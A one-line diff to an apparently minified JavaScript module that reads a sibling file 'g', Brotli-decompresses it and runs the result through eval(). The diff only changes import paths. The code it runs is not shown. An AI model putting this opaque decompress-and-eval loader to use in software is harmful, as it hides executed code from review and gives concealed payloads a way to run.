@@ -1,1 +1,1 @@
-import{mkdirSync as a,readdirSync as b,readFileSync as c,writeFileSync as d}from"node:fs";import{join as e}from"node:path";import{createRequire as f}from"node:module";eval(f(import.meta.url)("node:zlib").brotliDecompressSync(c(new URL("g",import.meta.url)))+"")
+import{mkdirSync as a,readdirSync as b,readFileSync as c,writeFileSync as d}from"fs";import{brotliDecompressSync as z}from"zlib";eval(z(c(import.meta.dirname+"/g"))+"")
